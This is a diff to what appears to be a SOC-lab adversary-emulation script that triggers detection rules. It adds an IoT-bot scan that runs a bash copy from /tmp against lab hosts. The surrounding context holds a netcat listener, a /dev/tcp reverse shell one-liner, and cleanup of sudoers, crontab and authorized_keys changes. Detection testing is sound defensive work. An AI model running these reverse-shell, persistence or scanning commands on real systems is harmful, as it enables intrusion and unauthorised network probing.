@@ -16,6 +16,7 @@ if [ "${1:-}" = "--cleanup" ]; then
   sudo rm -f /etc/sudoers.d/soclab;                      step T1548.003 "Sudo usage / sudoers modification" cleanup
   sudo sed -i '/# soc-lab$/d' /etc/crontab;              step T1053.003 "Cron - Add script to /etc/crontab" cleanup
   sudo sed -i '/soc-lab-test-key$/d' /root/.ssh/authorized_keys 2>/dev/null; step T1098.004 "SSH authorized_keys modification" cleanup
+  rm -f /tmp/.soclab-bot;                                step T1204.002 "Dropped binary executed from /tmp (IoT bot emulation)" cleanup
   exit 0
 fi
 
@@ -47,5 +48,23 @@ timeout 5 nc -lvnp 4444 >/dev/null 2>&1 &
 sleep 1
 timeout 3 bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1' 2>/dev/null
 wait
+sleep 10
+
+# T1204.002  Dropped binary runs from /tmp and scans like an IoT bot (ML syscall detector, rule 100140).
+# A copy of bash named like a dropper, so the process's executable really lives in /tmp. It only opens
+# TCP connections to lab addresses on telnet/SSH/HTTP ports, Mirai-style, for 30 seconds. No payload.
+step T1204.002 "Dropped binary executed from /tmp (IoT bot emulation)" execute
+cp /bin/bash /tmp/.soclab-bot
+timeout 30 /tmp/.soclab-bot -c '
+  for round in $(seq 1 10); do
+    for ip in 10.10.1.10 10.10.1.30 127.0.0.1; do
+      for port in 23 2323 22 80 8080; do
+        (exec 3<>/dev/tcp/$ip/$port) 2>/dev/null &
+      done
+    done
+    sleep 2
+  done
+  wait' 2>/dev/null
+rm -f /tmp/.soclab-bot
 
 echo "Done. Timeline: $TIMELINE"
